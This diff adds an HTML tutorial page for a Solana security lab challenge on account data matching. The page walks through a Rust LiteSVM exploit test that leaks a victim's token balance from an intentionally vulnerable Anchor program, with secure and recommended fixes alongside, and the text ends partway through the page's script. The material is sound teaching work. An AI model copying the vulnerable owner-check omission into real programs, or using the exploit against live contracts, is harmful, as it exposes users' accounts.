@@ -1,0 +1,824 @@
+<!DOCTYPE html>
+<html lang="en" class="dark">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Challenge 1: Account Data Matching — Sealevel Attacks</title>
+  <script src="https://cdn.tailwindcss.com"></script>
+  <script src="https://unpkg.com/lucide@latest"></script>
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link
+    href="https://fonts.googleapis.com/css2?family=Fira+Code:wght@400;500;600&family=Inter:wght@400;500;600;700&display=swap"
+    rel="stylesheet"
+  />
+  <script>
+    tailwind.config = {
+      darkMode: 'class',
+      theme: {
+        extend: {
+          fontFamily: {
+            sans: ['Inter', 'sans-serif'],
+            mono: ['Fira Code', 'monospace'],
+          },
+          colors: {
+            cyber: {
+              bg: '#080B11',
+              card: '#0F1623',
+              hover: '#162032',
+              border: '#1E293B',
+              solana: '#14F195',
+              purple: '#9945FF',
+            },
+          },
+        },
+      },
+    };
+  </script>
+  <style>
+    body {
+      background-color: #080b11;
+      color: #e2e8f0;
+    }
+    ::-webkit-scrollbar {
+      width: 8px;
+      height: 8px;
+    }
+    ::-webkit-scrollbar-track {
+      background: #080b11;
+    }
+    ::-webkit-scrollbar-thumb {
+      background: #1e293b;
+      border-radius: 4px;
+    }
+    ::-webkit-scrollbar-thumb:hover {
+      background: #334155;
+    }
+  </style>
+</head>
+<body class="font-sans antialiased min-h-screen flex flex-col">
+  <!-- Header -->
+  <header class="sticky top-0 z-30 border-b border-cyber-border bg-cyber-bg/90 backdrop-blur-md">
+    <div class="max-w-6xl mx-auto px-4 sm:px-6 h-16 flex items-center justify-between gap-3">
+      <div class="flex items-center gap-3 min-w-0">
+        <div class="w-9 h-9 rounded-xl bg-cyber-solana/10 border border-cyber-solana/30 flex items-center justify-center shrink-0">
+          <i data-lucide="database-zap" class="w-5 h-5 text-cyber-solana"></i>
+        </div>
+        <div class="min-w-0">
+          <h1 class="text-sm sm:text-base font-bold text-white truncate">
+            Challenge 1: Account Data Matching
+          </h1>
+          <p class="text-[11px] sm:text-xs font-mono text-zinc-400 truncate">
+            tests/challenge_1_data_matching.rs • LiteSVM Exploit Lab
+          </p>
+        </div>
+      </div>
+
+      <!-- Right Action Controls -->
+      <div class="flex items-center gap-1.5 shrink-0">
+        <button
+          onclick="openCodeModal('test')"
+          class="flex items-center gap-1.5 px-3 py-1.5 rounded-lg text-xs font-medium bg-cyber-card hover:bg-cyber-hover border border-cyber-border text-zinc-300 hover:text-white transition cursor-pointer"
+          title="View or copy the complete Rust test file"
+        >
+          <i data-lucide="file-code-2" class="w-4 h-4 text-cyber-purple"></i>
+          <span class="hidden sm:inline">Full File</span>
+          <span class="sm:hidden">Test</span>
+        </button>
+        <button
+          onclick="openCodeModal('insecure')"
+          class="px-2.5 py-1.5 rounded-lg text-xs font-mono bg-red-500/10 hover:bg-red-500/20 text-red-400 border border-red-500/30 transition cursor-pointer"
+        >
+          Insecure
+        </button>
+        <button
+          onclick="openCodeModal('secure')"
+          class="px-2.5 py-1.5 rounded-lg text-xs font-mono bg-amber-500/10 hover:bg-amber-500/20 text-amber-300 border border-amber-500/30 transition cursor-pointer"
+        >
+          Secure
+        </button>
+        <button
+          onclick="openCodeModal('recommended')"
+          class="px-2.5 py-1.5 rounded-lg text-xs font-mono bg-emerald-500/10 hover:bg-emerald-500/20 text-emerald-400 border border-emerald-500/30 transition cursor-pointer"
+        >
+          Recommended
+        </button>
+      </div>
+    </div>
+  </header>
+
+  <!-- Main Content -->
+  <main class="max-w-6xl w-full mx-auto px-4 sm:px-6 py-6 sm:py-8 flex-1 space-y-6">
+    <!-- Vulnerability Summary Banner -->
+    <section class="rounded-2xl border border-cyber-border bg-cyber-card p-5 sm:p-6">
+      <div class="flex flex-col sm:flex-row sm:items-center justify-between gap-4">
+        <div class="space-y-1.5">
+          <div class="inline-flex items-center gap-1.5 px-2.5 py-0.5 rounded-full text-[11px] font-mono bg-red-500/10 text-red-400 border border-red-500/25">
+            <i data-lucide="shield-alert" class="w-3.5 h-3.5"></i>
+            <span>Data Validation Flaw</span>
+          </div>
+          <h2 class="text-lg sm:text-xl font-bold text-white">
+            Unpacking a Token Account Without Checking Who Owns It
+          </h2>
+          <p class="text-sm text-zinc-400 leading-relaxed max-w-3xl">
+            Even though the attacker signs with <span class="font-mono text-zinc-200">authority: Signer&lt;'info&gt;</span>, the insecure program unpacks <span class="font-mono text-zinc-200">token</span> without checking <span class="font-mono text-red-400">authority.key == &amp;token.owner</span>. An attacker can sign as themselves and pass the <strong>victim's</strong> real 165-byte SPL token account to leak its balance (<span class="font-mono text-cyber-solana">1000000</span>).
+          </p>
+        </div>
+        <div class="flex items-center gap-3 shrink-0">
+          <div class="text-right">
+            <div id="progressLabel" class="text-xs font-mono text-cyber-solana">0 / 11 steps</div>
+            <div class="w-32 h-2 bg-zinc-800 rounded-full overflow-hidden mt-1">
+              <div id="progressBar" class="h-full bg-cyber-solana transition-all duration-300" style="width: 0%"></div>
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- Step Navigation & Active Card -->
+    <section class="grid grid-cols-1 lg:grid-cols-12 gap-5">
+      <!-- Left: Step List -->
+      <aside class="lg:col-span-4 space-y-2" id="stepList"></aside>
+
+      <!-- Right: Active Step Viewer -->
+      <div class="lg:col-span-8">
+        <div class="rounded-2xl border border-cyber-border bg-cyber-card overflow-hidden flex flex-col h-full">
+          <div class="px-5 py-4 border-b border-cyber-border flex items-center justify-between gap-3 bg-zinc-950/60">
+            <div>
+              <span id="activeStepPhase" class="text-[11px] font-mono uppercase tracking-wider text-cyber-purple font-semibold"></span>
+              <h3 id="activeStepPrompt" class="text-base font-bold text-white mt-0.5"></h3>
+            </div>
+            <button
+              id="toggleDoneBtn"
+              onclick="toggleCurrentStepDone()"
+              class="inline-flex items-center gap-1.5 px-3 py-1.5 rounded-lg text-xs font-mono border transition cursor-pointer shrink-0"
+            >
+              <i data-lucide="check-circle-2" class="w-4 h-4"></i>
+              <span>Mark Done</span>
+            </button>
+          </div>
+
+          <div class="p-5 space-y-4 flex-1">
+            <p id="activeStepDetail" class="text-sm text-zinc-300 leading-relaxed"></p>
+
+            <div class="rounded-xl border border-cyber-border bg-zinc-950 overflow-hidden">
+              <div class="px-4 py-2 border-b border-cyber-border flex items-center justify-between bg-cyber-bg/60">
+                <span class="text-[11px] font-mono text-zinc-400">Rust Snippet</span>
+                <button
+                  onclick="copyActiveStepCode()"
+                  class="inline-flex items-center gap-1 text-[11px] font-mono text-zinc-400 hover:text-cyber-solana transition cursor-pointer"
+                >
+                  <i data-lucide="copy" class="w-3.5 h-3.5"></i>
+                  <span id="stepCopyText">Copy</span>
+                </button>
+              </div>
+              <pre id="activeStepCode" class="p-4 font-mono text-xs sm:text-[13px] leading-relaxed overflow-x-auto text-zinc-300"></pre>
+            </div>
+          </div>
+
+          <div class="px-5 py-3.5 border-t border-cyber-border flex items-center justify-between bg-zinc-950/40">
+            <button
+              id="prevBtn"
+              onclick="selectStep(currentStepIndex - 1)"
+              class="inline-flex items-center gap-1.5 px-3 py-1.5 rounded-lg text-xs font-medium bg-cyber-bg hover:bg-cyber-hover border border-cyber-border text-zinc-300 disabled:opacity-40 disabled:cursor-not-allowed transition cursor-pointer"
+            >
+              <i data-lucide="chevron-left" class="w-4 h-4"></i>
+              <span>Previous</span>
+            </button>
+            <span id="stepCounter" class="text-xs font-mono text-zinc-400"></span>
+            <button
+              id="nextBtn"
+              onclick="selectStep(currentStepIndex + 1)"
+              class="inline-flex items-center gap-1.5 px-3 py-1.5 rounded-lg text-xs font-medium bg-cyber-solana text-zinc-950 hover:bg-emerald-400 disabled:opacity-40 disabled:cursor-not-allowed transition cursor-pointer"
+            >
+              <span>Next</span>
+              <i data-lucide="chevron-right" class="w-4 h-4"></i>
+            </button>
+          </div>
+        </div>
+      </div>
+    </section>
+  </main>
+
+  <!-- Tabbed Full File & Programs Modal -->
+  <div id="fullCodeModal" class="fixed inset-0 z-50 hidden bg-black/80 backdrop-blur-sm flex items-center justify-center p-4">
+    <div class="bg-cyber-card border border-cyber-border rounded-2xl max-w-4xl w-full max-h-[88vh] flex flex-col shadow-2xl overflow-hidden">
+      <!-- Modal Header -->
+      <div class="px-5 py-4 border-b border-cyber-border flex items-center justify-between gap-3 bg-zinc-950">
+        <div class="flex items-center gap-2.5 min-w-0">
+          <i data-lucide="file-code-2" class="w-5 h-5 text-cyber-solana shrink-0"></i>
+          <div class="min-w-0">
+            <h3 id="modalTitle" class="text-sm sm:text-base font-bold text-white font-mono truncate">
+              tests/challenge_1_data_matching.rs
+            </h3>
+            <p id="modalSubtitle" class="text-xs text-zinc-400 truncate">
+              Ready to paste into your local repo or study offline
+            </p>
+          </div>
+        </div>
+        <div class="flex items-center gap-2 shrink-0">
+          <button
+            id="copyFullCodeBtn"
+            onclick="copyActiveModalCode()"
+            class="flex items-center gap-1.5 px-3 py-1.5 rounded-lg text-xs font-semibold bg-cyber-solana text-zinc-950 hover:bg-emerald-400 transition cursor-pointer"
+          >
+            <i data-lucide="copy" class="w-3.5 h-3.5"></i>
+            <span id="copyBtnText">Copy Code</span>
+          </button>
+          <button
+            id="closeModalBtn"
+            class="p-1.5 rounded-lg text-zinc-400 hover:text-white hover:bg-zinc-800 transition cursor-pointer"
+          >
+            <i data-lucide="x" class="w-5 h-5"></i>
+          </button>
+        </div>
+      </div>
+
+      <!-- Tabs -->
+      <div class="px-5 pt-2 border-b border-cyber-border bg-cyber-bg flex items-center gap-1 overflow-x-auto">
+        <button onclick="switchModalTab('test')" data-tab="test" class="modal-tab px-3 py-2 text-xs font-mono border-b-2 transition cursor-pointer whitespace-nowrap">
+          Full Test
+        </button>
+        <button onclick="switchModalTab('insecure')" data-tab="insecure" class="modal-tab px-3 py-2 text-xs font-mono border-b-2 transition cursor-pointer whitespace-nowrap">
+          Insecure
+        </button>
+        <button onclick="switchModalTab('secure')" data-tab="secure" class="modal-tab px-3 py-2 text-xs font-mono border-b-2 transition cursor-pointer whitespace-nowrap">
+          Secure
+        </button>
+        <button onclick="switchModalTab('recommended')" data-tab="recommended" class="modal-tab px-3 py-2 text-xs font-mono border-b-2 transition cursor-pointer whitespace-nowrap">
+          Recommended
+        </button>
+      </div>
+
+      <!-- Beginner-Level Note Banner -->
+      <div id="modalNoteBox" class="px-5 py-3.5 border-b border-cyber-border text-xs sm:text-sm leading-relaxed">
+        <div id="modalNoteBadge" class="font-mono text-[11px] uppercase tracking-wider font-semibold mb-1"></div>
+        <p id="modalNoteText" class="text-zinc-300"></p>
+      </div>
+
+      <!-- Modal Code Body -->
+      <div class="p-4 sm:p-6 overflow-y-auto bg-zinc-950 font-mono text-xs sm:text-[13px] leading-relaxed text-zinc-300">
+        <pre id="fullCommentedCodeBlock" class="whitespace-pre overflow-x-auto"></pre>
+      </div>
+    </div>
+  </div>
+
+  <script>
+    const CHALLENGE_STEPS = [
+      {
+        id: '1',
+        phase: 'Setup',
+        prompt: 'Boot LiteSVM and read the compiled insecure .so binary from disk',
+        detail: 'Initializes an in-memory Solana validator, reads the compiled SBF program binary, and parses the declare_id! program address.',
+        code: `let mut svm = LiteSVM::new();
+let program_bytes = std::fs::read(
+    "../programs/1-account-data-matching/insecure/target/deploy/account_data_matching_insecure.so",
+)
+.expect("Failed to read .so file from disk");
+let program_id = Address::from_str("Fg6PaFpoGXkYsidMpWTK6W2BeZ7FEfcYkg476zPFsLnS").unwrap();`
+      },
+      {
+        id: '2',
+        phase: 'Setup',
+        prompt: 'First svm.set_account (The Code): Load program under BPFLoader2',
+        detail: 'Places the compiled .so binary at program_id with executable: true and owner set to BPFLoader2 so Solana knows this account holds executable bytecode rather than user data.',
+        code: `let bpf_loader_v2 = Address::from_str("BPFLoader2111111111111111111111111111111111").unwrap();
+svm.set_account(
+    program_id,
+    Account {
+        lamports: 1_000_000_000,
+        data: program_bytes,
+        owner: bpf_loader_v2,
+        executable: true,
+        rent_epoch: 0,
+    },
+)
+.expect("Failed to load program account into LiteSVM");`
+      },
+      {
+        id: '3',
+        phase: 'Setup',
+        prompt: 'Generate attacker, victim, mint, and victim_token_account addresses',
+        detail: 'Creates the keypairs and funds the attacker with 1 SOL (1_000_000_000 lamports) so they can pay the transaction fee.',
+        code: `let attacker = Keypair::new();
+let victim = Keypair::new();
+let mint = Address::new_unique();
+let victim_token_account = Address::new_unique();
+svm.airdrop(&attacker.pubkey(), 1_000_000_000).unwrap();`
+      },
+      {
+        id: '4',
+        phase: 'State Prep',
+        prompt: 'Manually pack the 165-byte SPL Token Account layout into memory',
+        detail: 'Instead of deploying the SPL Token program and sending setup transactions, we write the exact bytes SplTokenAccount::unpack() expects: mint [0..32], owner [32..64], amount [64..72] (little-endian u64 = 1_000_000), and AccountState [108] = 1 (Initialized).',
+        code: `let mut token_data = vec![0u8; 165];
+token_data[0..32].copy_from_slice(mint.as_ref());
+token_data[32..64].copy_from_slice(victim.pubkey().as_ref());
+token_data[64..72].copy_from_slice(&1_000_000u64.to_le_bytes());
+token_data[108] = 1;`
+      },
+      {
+        id: '5',
+        phase: 'State Prep',
+        prompt: 'Second svm.set_account (The State): Inject victim\'s token account',
+        detail: 'Writes the 165-byte SPL Token account into LiteSVM\'s ledger owned by the real SPL Token Program ID (TokenkegQfeZyiNwAJbNbGKPFXCWuBvf9Ss623VQ5DA).',
+        code: `let spl_token_program_id = Address::from_str("TokenkegQfeZyiNwAJbNbGKPFXCWuBvf9Ss623VQ5DA").unwrap();
+svm.set_account(
+    victim_token_account,
+    Account {
+        lamports: 1_000_000_000,
+        data: token_data,
+        owner: spl_token_program_id,
+        executable: false,
+        rent_epoch: 0,
+    },
+)
+.expect("Failed to inject victim SPL token account");`
+      },
+      {
+        id: '6',
+        phase: 'Exploit Craft',
+        prompt: 'Build the accounts list pairing victim\'s token account with attacker as signer',
+        detail: 'The token account is a data account (not a wallet, so is_signer = false). The attacker sets is_signer = true. The bug is that the program never verifies token.owner == attacker.pubkey().',
+        code: `let accounts = vec![
+    AccountMeta::new_readonly(victim_token_account, false),
+    AccountMeta::new_readonly(attacker.pubkey(), true),
+];`
+      },
+      {
+        id: '7',
+        phase: 'Exploit Craft',
+        prompt: 'Set the 8-byte Anchor discriminator for log_message and build Instruction',
+        detail: 'Packages the target program address, the ordered account list, and the 8-byte selector [0x94, 0x04, 0x2c, 0x22, 0xca, 0x05, 0x53, 0x73] into a single Solana Instruction.',
+        code: `let discriminator = vec![0x94, 0x04, 0x2c, 0x22, 0xca, 0x05, 0x53, 0x73];
+let instruction = Instruction {
+    program_id,
+    accounts,
+    data: discriminator,
+};`
+      },
+      {
+        id: '8',
+        phase: 'Execution',
+        prompt: 'Fetch latest blockhash and sign transaction solely with attacker',
+        detail: 'Uses attacker as both fee payer and sole signer. Anchor\'s Signer<\'info> check passes because attacker legitimately signed.',
+        code: `let blockhash = svm.latest_blockhash();
+let tx = Transaction::new_signed_with_payer(
+    &[instruction],
+    Some(&attacker.pubkey()),
+    &[&attacker],
+    blockhash,
+);`
+      },
+      {
+        id: '9',
+        phase: 'Execution',
+        prompt: 'Submit transaction to LiteSVM and assert result.is_ok()',
+        detail: 'Runs the instruction against the compiled .so binary and verifies the transaction was not rejected.',
+        code: `let result = svm.send_transaction(tx);
+assert!(
+    result.is_ok(),
+    "Exploit failed: transaction was rejected with {:?}",
+    result.err()
+);`
+      },
+      {
+        id: '10',
+        phase: 'Assert',
+        prompt: 'Extract and print transaction logs, then assert the victim\'s balance leaked',
+        detail: 'Confirms the insecure program unpacked the victim\'s token account and emitted "Program log: Your account balance is: 1000000".',
+        code: `let logs = result.unwrap().logs;
+println!("Transaction Logs:\\n{:#?}", logs);
+
+let expected_log = "Program log: Your account balance is: 1000000";
+assert!(
+    logs.iter().any(|log| log.contains(expected_log)),
+    "Expected log '{}' not found in logs: {:?}",
+    expected_log,
+    logs
+);`
+      },
+      {
+        id: '11',
+        phase: 'Run',
+        prompt: 'Run the working exploit test with stdout visible',
+        detail: 'Executes just this challenge test file and prints the full transaction logs using --nocapture.',
+        code: `// Run: cargo test --test challenge_1_data_matching -- --nocapture`
+      }
+    ];
+
+    const FULL_COMMENTED_RUST_FILE = `use litesvm::LiteSVM;
+use solana_account::Account;
+use solana_address::Address;
+use solana_instruction::{AccountMeta, Instruction};
+use solana_keypair::Keypair;
+use solana_signer::Signer;
+use solana_transaction::Transaction;
+use std::str::FromStr;
+
+#[test]
+fn test_account_data_matching_exploit() {
+    let mut svm = LiteSVM::new();
+
+    // Reads the .so file from path
+    let program_bytes = std::fs::read(
+        "../programs/1-account-data-matching/insecure/target/deploy/account_data_matching_insecure.so",
+    )
+    .expect("Failed to read .so file from disk");
+
+    // Program id is derived from vulnerable program declare_id!
+    let program_id = Address::from_str("Fg6PaFpoGXkYsidMpWTK6W2BeZ7FEfcYkg476zPFsLnS").unwrap();
+
+    // bpf loader is the program account owner that says data field is compiled machine code
+    // rather than user data
+    let bpf_loader_v2 = Address::from_str("BPFLoader2111111111111111111111111111111111").unwrap();
+
+    // First svm.set_account (The Code)
+    // Places the compiled .so binary at program_id executable: true, owned by BPFLoader2
+    // Without this, Solana wouldn't know what smart contract code to run when invoked
+    svm.set_account(
+        program_id,
+        Account {
+            lamports: 1_000_000_000,
+            data: program_bytes,
+            owner: bpf_loader_v2,
+            executable: true,
+            rent_epoch: 0,
+        },
+    )
+    .expect("Failed to load program account into LiteSVM");
+
+    // Generate keypairs and token mint as well as an address of
+    // where the victim's token account will live on the ledger
+    let attacker = Keypair::new();
+    let victim = Keypair::new();
+    let mint = Address::new_unique();
+    let victim_token_account = Address::new_unique();
+    svm.airdrop(&attacker.pubkey(), 1_000_000_000).unwrap();
+
+    // 165 byte binary layout: spl_token::state::Account
+    // Instead of deploying the SPL Token program and sending transactions,
+    // we pack those exact bytes directly into memory
+    let mut token_data = vec![0u8; 165];
+    token_data[0..32].copy_from_slice(mint.as_ref());
+    token_data[32..64].copy_from_slice(victim.pubkey().as_ref());
+    // Store the token amount as a 64-bit unsigned integer in little-endian byte order
+    token_data[64..72].copy_from_slice(&1_000_000u64.to_le_bytes());
+    // Byte 108 is the AccountState enum byte (0 = Uninitialized, 1 = Initialized, 2 = Frozen)
+    token_data[108] = 1;
+
+    // parse the mainnet/devnet public key of the SPL Token program into an address
+    let spl_token_program_id = Address::from_str("TokenkegQfeZyiNwAJbNbGKPFXCWuBvf9Ss623VQ5DA").unwrap();
+
+    // Second svm.set_account (The State)
+    // Write the SPL Token account into LiteSVM's ledger at the victim_token_account address
+    svm.set_account(
+        victim_token_account,
+        Account {
+            lamports: 1_000_000_000,
+            data: token_data,
+            owner: spl_token_program_id,
+            executable: false,
+            rent_epoch: 0,
+        },
+    )
+    .expect("Failed to inject victim SPL token account");
+
+    // attacker is_signer is set to true; victim token account is just a data account
+    // Bug: The program verifies attacker signed as authority, but never checks the victim's
+    //      internal owner field actually matches attacker.pubkey()
+    let accounts = vec![
+        AccountMeta::new_readonly(victim_token_account, false),
+        AccountMeta::new_readonly(attacker.pubkey(), true),
+    ];
+
+    // First 8 bytes of sha256("global:log_message")
+    // This is how anchor points to the fn
+    let discriminator = vec![0x94, 0x04, 0x2c, 0x22, 0xca, 0x05, 0x53, 0x73];
+
+    // Packages the target program address, the ordered account list, and the 8-byte
+    // instruction selector into a single Solana instruction.
+    let instruction = Instruction {
+        program_id,
+        accounts,
+        data: discriminator,
+    };
+
+    // Fetch the current simulated blockhash from LiteSVM
+    let blockhash = svm.latest_blockhash();
+
+    // Assemble and sign transaction
+    let tx = Transaction::new_signed_with_payer(
+        &[instruction],
+        Some(&attacker.pubkey()),
+        &[&attacker],
+        blockhash,
+    );
+
+    // Submit the tx to the LiteSVM runtime; verifies signatures, loads the accounts, runs .so
+    let result = svm.send_transaction(tx);
+    assert!(
+        result.is_ok(),
+        "Exploit failed: transaction was rejected with {:?}",
+        result.err()
+    );
+
+    // Extracts the msg!(...) output emitted by the on-chain program and prints it
+    let logs = result.unwrap().logs;
+    println!("Transaction Logs:\\n{:#?}", logs);
+
+    // Proves the vuln succeeded
+    let expected_log = "Program log: Your account balance is: 1000000";
+    assert!(
+        logs.iter().any(|log| log.contains(expected_log)),
+        "Expected log '{}' not found in logs: {:?}",
+        expected_log,
+        logs
+    );
+}
+// Run: cargo test --test challenge_1_data_matching -- --nocapture`;
+
+    const MODAL_FILES = {
+      test: {
+        title: 'tests/challenge_1_data_matching.rs',
+        subtitle: 'Working LiteSVM exploit PoC synced with commit a6bf5c5',
+        badge: 'Exploit Proof of Concept',
+        badgeClass: 'text-cyber-solana',
+        boxClass: 'bg-cyber-solana/5',
+        note: 'Manually packs a 165-byte SPL Token Account owned by the victim (1,000,000 tokens), loads the insecure .so binary under BPFLoader2, and calls log_message signed only by the attacker. Because the program never checks authority.key == &token.owner, it logs the victim\'s balance.',
+        code: FULL_COMMENTED_RUST_FILE,
+      },
+      insecure: {
+        title: 'programs/1-account-data-matching/insecure/src/lib.rs',
+        subtitle: 'Vulnerable Anchor program — never checks token.owner',
+        badge: 'Vulnerable — Missing Data Match Check',
+        badgeClass: 'text-red-400',
+        boxClass: 'bg-red-500/5',
+        note: 'The authority IS a valid Signer, which tricks beginners into thinking it\'s safe. However, the program unpacks the token account and prints its balance without checking that ctx.accounts.authority.key actually matches token.owner inside the account data.',
+        code: `use anchor_lang::prelude::*;
+use anchor_lang::solana_program::program_pack::Pack;
+use spl_token::state::Account as SplTokenAccount;
+
+declare_id!("Fg6PaFpoGXkYsidMpWTK6W2BeZ7FEfcYkg476zPFsLnS");
+
+#[program]
+pub mod account_data_matching_insecure {
+    use super::*;
+
+    pub fn log_message(ctx: Context<LogMessage>) -> Result<()> {
+        let token = SplTokenAccount::unpack(&ctx.accounts.token.data.borrow())?;
+        msg!("Your account balance is: {}", token.amount);
+        Ok(())
+    }
+}
+
+#[derive(Accounts)]
+pub struct LogMessage<'info> {
+    token: AccountInfo<'info>,
+    authority: Signer<'info>,
+}`,
+      },
+      secure: {
+        title: 'programs/1-account-data-matching/secure/src/lib.rs',
+        subtitle: 'Manually patched with an explicit owner match check',
+        badge: 'Fixed Manually — Explicit Authority Match',
+        badgeClass: 'text-amber-300',
+        boxClass: 'bg-amber-500/5',
+        note: 'Adds an explicit check right after unpacking: if ctx.accounts.authority.key != &token.owner, return Err(ProgramError::InvalidAccountData). Now the person signing the transaction must actually be the owner listed inside the token account.',
+        code: `use anchor_lang::prelude::*;
+use anchor_lang::solana_program::program_pack::Pack;
+use spl_token::state::Account as SplTokenAccount;
+
+declare_id!("Fg6PaFpoGXkYsidMpWTK6W2BeZ7FEfcYkg476zPFsLnS");
+
+#[program]
+pub mod account_data_matching_secure {
+    use super::*;
+
+    pub fn log_message(ctx: Context<LogMessage>) -> ProgramResult {
+        let token = SplTokenAccount::unpack(&ctx.accounts.token.data.borrow())?;
+        if ctx.accounts.authority.key != &token.owner {
+            return Err(ProgramError::InvalidAccountData);
+        }
+        msg!("Your acocunt balance is: {}", token.amount);
+        Ok(())
+    }
+}
+
+#[derive(Accounts)]
+pub struct LogMessage<'info> {
+    token: AccountInfo<'info>,
+    authority: Signer<'info>,
+}`,
+      },
+      recommended: {
+        title: 'programs/1-account-data-matching/recommended/src/lib.rs',
+        subtitle: 'Idiomatic Anchor fix using typed TokenAccount + constraint',
+        badge: 'Best Practice — Anchor Constraint Attribute',
+        badgeClass: 'text-emerald-400',
+        boxClass: 'bg-emerald-500/5',
+        note: 'Uses Account<\'info, TokenAccount> (which automatically checks the account is a valid SPL Token Account) plus #[account(constraint = authority.key == &token.owner)]. Anchor verifies both rules before log_message ever runs.',
+        code: `use anchor_lang::prelude::*;
+use anchor_spl::token::TokenAccount;
+
+declare_id!("Fg6PaFpoGXkYsidMpWTK6W2BeZ7FEfcYkg476zPFsLnS");
+
+#[program]
+pub mod account_data_matching_recommended {
+    use super::*;
+
+    pub fn log_message(ctx: Context<LogMessage>) -> ProgramResult {
+        msg!("Your account balance is: {}", ctx.accounts.token.amount);
+        Ok(())
+    }
+}
+
+#[derive(Accounts)]
+pub struct LogMessage<'info> {
+    #[account(constraint = authority.key == &token.owner)]
+    token: Account<'info, TokenAccount>,
+    authority: Signer<'info>,
+}`,
+      },
+    };
+
+    function escapeHtml(text) {
+      return text
+        .replace(/&/g, '&amp;')
+        .replace(/</g, '&lt;')
+        .replace(/>/g, '&gt;');
+    }
+
+    function highlightRust(code) {
+      const escaped = escapeHtml(code);
+      const tokenRegex =
+        /(\/\/[^\n]*|"(?:\\.|[^"\\])*"|#\[[^\]]*\]|\b(?:use|fn|let|mut|pub|mod|struct|impl|if|return|true|false|Some|None|Ok|Err)\b|\b[a-zA-Z_][a-zA-Z0-9_]*!|\b(?:LiteSVM|Account|AccountInfo|Address|AccountMeta|Instruction|Keypair|Pubkey|Signer|Transaction|FromStr|String|Context|Result|ProgramResult|ProgramError|LogMessage|SplTokenAccount|TokenAccount|AccountState|Pack)\b|\b(?:0x[0-9a-fA-F]+|[0-9][0-9_]*)\b)/g;
+
+      return escaped.replace(tokenRegex, (match) => {
+        if (match.startsWith('//')) {
+          return `<span class="text-zinc-500 italic">${match}</span>`;
+        }
+        if (match.startsWith('"')) {
+          return `<span class="text-amber-300">${match}</span>`;
+        }
+        if (match.startsWith('#[')) {
+          return `<span class="text-purple-400">${match}</span>`;
+        }
+        if (match.endsWith('!')) {
+          return `<span class="text-sky-400">${match}</span>`;
+        }
+        if (/^(use|fn|let|mut|pub|mod|struct|impl|if|return|true|false|Some|None|Ok|Err)$/.test(match)) {
+          return `<span class="text-cyber-purple font-medium">${match}</span>`;
+        }
+        if (/^(0x[0-9a-fA-F]+|[0-9][0-9_]*)$/.test(match)) {
+          return `<span class="text-rose-300">${match}</span>`;
+        }
+        return `<span class="text-cyber-solana">${match}</span>`;
+      });
+    }
+
+    let currentStepIndex = 0;
+    const completedSteps = new Set(JSON.parse(localStorage.getItem('ch1_adm_done_steps') || '[]'));
+
+    function renderStepList() {
+      const container = document.getElementById('stepList');
+      container.innerHTML = CHALLENGE_STEPS.map((step, i) => {
+        const isActive = i === currentStepIndex;
+        const isDone = completedSteps.has(step.id);
+        return `
+          <button
+            onclick="selectStep(${i})"
+            class="w-full text-left px-4 py-3 rounded-xl border transition flex items-start gap-3 cursor-pointer ${
+              isActive
+                ? 'bg-cyber-hover border-cyber-solana/60 text-white'
+                : 'bg-cyber-card border-cyber-border text-zinc-400 hover:bg-cyber-hover/60 hover:text-zinc-200'
+            }"
+          >
+            <span class="mt-0.5 w-6 h-6 rounded-lg font-mono text-xs flex items-center justify-center shrink-0 ${
+              isDone
+                ? 'bg-cyber-solana/20 text-cyber-solana border border-cyber-solana/40'
+                : isActive
+                ? 'bg-cyber-purple/20 text-cyber-purple border border-cyber-purple/40'
+                : 'bg-zinc-900 text-zinc-500 border border-cyber-border'
+            }">
+              ${isDone ? '✓' : step.id}
+            </span>
+            <div class="min-w-0">
+              <div class="text-[10px] font-mono uppercase tracking-wider text-zinc-500">${step.phase}</div>
+              <div class="text-xs sm:text-sm font-medium leading-snug mt-0.5 truncate">${step.prompt}</div>
+            </div>
+          </button>
+        `;
+      }).join('');
+    }
+
+    function renderActiveStep() {
+      const step = CHALLENGE_STEPS[currentStepIndex];
+      const isDone = completedSteps.has(step.id);
+
+      document.getElementById('activeStepPhase').textContent = `Step ${step.id} • ${step.phase}`;
+      document.getElementById('activeStepPrompt').textContent = step.prompt;
+      document.getElementById('activeStepDetail').textContent = step.detail;
+      document.getElementById('activeStepCode').innerHTML = highlightRust(step.code);
+
+      const toggleBtn = document.getElementById('toggleDoneBtn');
+      toggleBtn.className = `inline-flex items-center gap-1.5 px-3 py-1.5 rounded-lg text-xs font-mono border transition cursor-pointer shrink-0 ${
+        isDone
+          ? 'bg-cyber-solana/20 text-cyber-solana border-cyber-solana/40'
+          : 'bg-cyber-bg text-zinc-400 border-cyber-border hover:text-white'
+      }`;
+      toggleBtn.querySelector('span').textContent = isDone ? 'Completed' : 'Mark Done';
+
+      document.getElementById('prevBtn').disabled = currentStepIndex === 0;
+      document.getElementById('nextBtn').disabled = currentStepIndex === CHALLENGE_STEPS.length - 1;
+      document.getElementById('stepCounter').textContent = `${currentStepIndex + 1} / ${CHALLENGE_STEPS.length}`;
+
+      const pct = Math.round((completedSteps.size / CHALLENGE_STEPS.length) * 100);
+      document.getElementById('progressLabel').textContent = `${completedSteps.size} / ${CHALLENGE_STEPS.length} steps`;
+      document.getElementById('progressBar').style.width = `${pct}%`;
+
+      lucide.createIcons();
+    }
+
+    function selectStep(index) {
+      if (index < 0 || index >= CHALLENGE_STEPS.length) return;
+      currentStepIndex = index;
+      renderStepList();
+      renderActiveStep();
+    }
+
+    function toggleCurrentStepDone() {
+      const id = CHALLENGE_STEPS[currentStepIndex].id;
+      if (completedSteps.has(id)) {
+        completedSteps.delete(id);
+      } else {
+        completedSteps.add(id);
+      }
+      localStorage.setItem('ch1_adm_done_steps', JSON.stringify([...completedSteps]));
+      renderStepList();
+      renderActiveStep();
+    }
+
+    function copyActiveStepCode() {
+      navigator.clipboard.writeText(CHALLENGE_STEPS[currentStepIndex].code).then(() => {
+        const el = document.getElementById('stepCopyText');
+        el.textContent = 'Copied!';
+        setTimeout(() => { el.textContent = 'Copy'; }, 1500);
+      });
+    }
+
+    // Modal Controls
+    let activeModalTab = 'test';
+    const modal = document.getElementById('fullCodeModal');
+
+    function openCodeModal(tab = 'test') {
+      switchModalTab(tab);
+      modal.classList.remove('hidden');
+    }
+
+    function switchModalTab(tab) {
+      activeModalTab = tab;
+      const entry = MODAL_FILES[tab];
+
